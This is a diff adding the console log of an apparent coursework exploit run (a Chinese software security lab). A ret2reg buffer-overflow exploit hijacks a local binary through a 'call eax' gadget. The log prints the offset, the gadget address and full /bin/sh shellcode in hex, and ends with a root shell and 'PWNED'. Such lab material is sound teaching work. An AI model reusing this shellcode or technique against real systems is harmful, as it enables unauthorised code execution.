@@ -1,0 +1,19 @@
+$ python3 src/exp/ret2reg_exp.py
+[*] target   = /mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2reg
+[*] offset   = 0x20c (524)
+[*] call eax = 0x804901d
+[*] shellcode (44 bytes) = 6a68682f2f2f73682f62696e89e368010101018134247269010131c9516a045901e15189e131d26a0b58cd80
+[*] argv[1] len = 528，末尾返回地址 = 0x804901d
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2reg'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2reg': pid 5461
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 102B
+[+] Receiving all data: Done (102B)
+[*] Process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2reg' stopped with exit code 0 (pid 5461)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED
+/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin
+[+] ret2reg 通过 call eax 执行 argv[1] 中 shellcode 拿到 shell：True
+[exit code: 0]
